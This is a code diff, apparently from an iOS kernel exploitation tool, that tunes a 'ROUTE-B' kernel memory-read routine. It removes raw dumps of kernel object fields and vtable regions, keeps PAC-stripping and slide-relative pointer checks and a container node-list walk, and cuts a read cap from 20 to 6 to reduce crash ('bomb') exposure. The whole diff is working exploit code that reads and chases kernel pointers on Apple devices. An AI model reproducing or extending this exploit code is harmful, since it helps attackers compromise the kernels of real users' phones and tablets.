@@ -1928,8 +1928,10 @@ typedef struct {
                 continue;
             }
             if (!word) continue;
-            [self emit:[NSString stringWithFormat:
-                @"ROUTE-B %@ win +0x%03zx=%@", tag, off, KRWHex64(word)]];
+            // beta112: the per-word win dump is REMOVED (fully decoded in
+            // revs 14-15: win+0x258 smear slot, +0x1000 bake records,
+            // +0xe10/18 = 2). Reads + target collection stay -- the dump
+            // was ~514 emits of pure format overhead in the bomb zone.
             uint64_t t = RouteBStripPAC(word);
             if (!RouteBPointerPlausible(t)) continue;
             // Skip pointers landing back in the image (window neighbourhood).
@@ -1962,9 +1964,8 @@ typedef struct {
                 uint64_t w = 0;
                 if (![self routeBReadQword:a value:&w]) continue;
                 if (!w) continue;
-                [self emit:[NSString stringWithFormat:
-                    @"ROUTE-B %@ vtreg +%03zx=%@", tag,
-                    (size_t)(a - vtLo), KRWHex64(w)]];
+                // beta112: raw vtreg emit removed (region decoded in
+                // beta96: fileoff-encoded code ptrs + gMetaClass ref).
                 uint64_t s = RouteBStripPAC(w);
                 if (s >= self.slide + 0xfffffe0008468000ULL &&
                     s < self.slide + 0xfffffe000b39c000ULL) {
@@ -2567,16 +2568,10 @@ typedef struct {
             uint64_t cobj = chaseContainerObj;
             [self emit:[NSString stringWithFormat:
                 @"ROUTE-B %@ cnode container=%@", tag, KRWHex64(cobj)]];
-            for (size_t off = 0x600; off <= 0x800; off += 8) {
-                uint64_t w = 0;
-                [self routeBReadQword:cobj + off value:&w];
-                if (w)
-                    [self emit:[NSString stringWithFormat:
-                        @"ROUTE-B %@ cnode +0x%03zx=%@", tag, off,
-                        KRWHex64(w)]];
-            }
-            [self routeBCrumb:[NSString stringWithFormat:
-                @"ROUTE-B %@ cnode dump done", tag]];
+            // beta112: the cnode 0x600..0x800 raw dump is REMOVED (record
+            // format decoded: {PAC(slots), counter, PAC(val), heapPtr};
+            // val-chase re-reads what it needs). Saves 64 reads + 64
+            // emits. The 0x668 node-list walk below stays.
             for (size_t off = 0x668; off <= 0x6a8; off += 0x10) {
                 uint64_t n0 = 0, n1 = 0;
                 [self routeBReadQword:cobj + off value:&n0];
@@ -2614,7 +2609,11 @@ typedef struct {
             NSMutableSet<NSNumber *> *valSeen = [NSMutableSet set];
             NSUInteger valDumped = 0;
             for (size_t off = 0x600; off <= 0x800; off += 0x20) {
-                if (valDumped >= 20) break;
+                // beta112: cap 20 -> 6. The val band is the device string
+                // heap (chain-225536: ANE RD/WR, ATC1, GFX0/1, dcpext,
+                // iommu-mapper...) -- 6 vals prove the band, 20 was only
+                // bomb exposure.
+                if (valDumped >= 6) break;
                 uint64_t raw = 0;
                 [self routeBReadQword:cobj + off + 0x10 value:&raw];
                 uint64_t val = RouteBStripPAC(raw);
